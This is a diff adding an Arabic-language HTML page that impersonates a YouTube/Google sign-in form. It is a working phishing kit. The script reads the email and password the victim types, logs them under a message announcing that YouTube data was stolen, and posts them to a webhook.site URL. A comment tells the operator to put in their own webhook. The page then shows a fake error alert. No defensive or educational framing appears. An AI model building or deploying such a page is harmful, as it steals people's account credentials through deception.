@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>YouTube</title>
+    <style>
+        body { font-family: 'Roboto', Arial; background: #0f0f0f; color: white; margin: 0; padding: 20px; }
+        .box { max-width: 420px; margin: 40px auto; background: #1f1f1f; padding: 30px; border-radius: 12px; }
+        input { width: 100%; padding: 14px; margin: 10px 0; background: #333; border: none; border-radius: 6px; color: white; font-size: 16px; }
+        button { width: 100%; padding: 14px; background: #ff0000; color: white; border: none; border-radius: 6px; font-size: 17px; font-weight: bold; }
+        .logo { font-size: 42px; margin-bottom: 20px; }
+    </style>
+</head>
+<body>
+    <div class="box">
+        <div class="logo">▶ YouTube</div>
+        <h2>تسجيل الدخول</h2>
+        <p>استخدم حساب Google للمتابعة</p>
+        
+        <form id="form">
+            <input type="email" id="email" placeholder="البريد الإلكتروني أو رقم الهاتف" required>
+            <input type="password" id="password" placeholder="كلمة المرور" required>
+            <button type="submit">التالي</button>
+        </form>
+    </div>
+
+    <script>
+        const webhook = "https://webhook.site/65743f16-8be1-4227-a0c8-c4b64d8b7505";   // ← غير "" بالرابط بتاع webhook.site
+
+        document.getElementById("form").addEventListener("submit", function(e) {
+            e.preventDefault();
+            const email = document.getElementById("email").value;
+            const password = document.getElementById("password").value;
+
+            console.log("%c✅ تم سرقة بيانات يوتيوب!", "color: red; font-size: 20px");
+            console.log("Email:", email);
+            console.log("Password:", password);
+
+            if (webhook) {
+                fetch(webhook, {
+                    method: "POST",
+                    body: JSON.stringify({email: email, password: password})
+                });
+            }
+
+            alert(" التحميل في خطأ )");
+        });
+    </script>
+</body>
+</html>
